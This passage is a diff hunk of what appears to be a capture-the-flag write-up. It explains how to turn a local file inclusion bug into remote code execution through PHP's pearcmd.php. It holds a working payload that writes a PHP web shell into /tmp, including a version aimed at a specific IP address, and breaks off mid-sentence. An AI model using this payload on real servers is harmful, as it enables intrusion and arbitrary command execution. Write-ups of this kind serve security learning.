@@ -292,7 +292,7 @@ did u know we can get RCE from LFI using pearcmd.php file ?
 
 `?file=/path/to/pearcmd.php&+config-create+/<?=system($_GET[1]);?>+/tmp/anyname.php`
 i try this
-http://167.99.34.2:8888/?+config-create+/&file=file:///usr/local/lib/php/pearcmd.php&/<?=system($_GET[2]);?>+/tmp/tyler.php
+`http://167.99.34.2:8888/?+config-create+/&file=file:///usr/local/lib/php/pearcmd.php&/<?=system($_GET[2]);?>+/tmp/tyler.php`
 ![Press enter or click to view image in full size](/images/21.png)
 
 it successfully created the file buuuuut
